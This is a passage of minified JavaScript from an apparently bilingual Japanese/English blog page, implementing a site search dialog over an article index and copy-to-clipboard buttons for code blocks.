e=d(o.value).trim().split(/\s+/),t=u.filter(t=>{let n=d([t.title,t.description,...t.tags].join(` `));return e.every(e=>n.includes(e))});c.textContent=l?`${t.length} results`:`${t.length} 件の記事`,s.replaceChildren(...t.map(e=>{let t=document.createElement(`a`);t.href=e.url,t.textContent=e.title;let n=document.createElement(`small`);return n.textContent=[e.date,...e.tags].join(` · `),t.append(n),t})),s.scrollTop=0}async function p(){if(i(!1),a.showModal(),o.focus(),!u){c.textContent=l?`Loading…`:`読み込み中…`;try{let e=await fetch(a.dataset.index);if(!e.ok)throw Error();u=await e.json(),f()}catch{c.textContent=l?`Could not load the article index.`:`記事を読み込めませんでした。`}}}document.querySelector(`.search-opener`).onclick=p,a.addEventListener(`click`,e=>{e.target===a&&a.close()}),o.oninput=f,o.onkeydown=e=>{e.key===`Enter`&&!e.isComposing&&s.querySelector(`a`)?.click()},document.addEventListener(`keydown`,e=>{e.key===`Escape`&&i(!1),e.key!==`/`||a.open||e.ctrlKey||e.metaKey||e.target instanceof HTMLElement&&e.target.closest(`input, textarea, select, [contenteditable]`)||(e.preventDefault(),p())});</script></body></html><script type="module">document.querySelectorAll(`.prose pre`).forEach(e=>{let t=document.createElement(`button`),n=document.documentElement.lang===`en`,r=n?`Copy`:`コピー`;t.textContent=r,t.onclick=async()=>{try{await navigator.clipboard.writeText(e.querySelector(`code`)?.textContent||``),t.textContent=n?`Copied`:`コピーしました`}catch{t.textContent=n?`Copy failed`:`コピーできませんでした`}setTimeout(()=>t.textContent=r,1800)};let i=document.createElement(`div`);i.className=`code-block`,e.replaceWith(i),i.append(t,e)});</script>
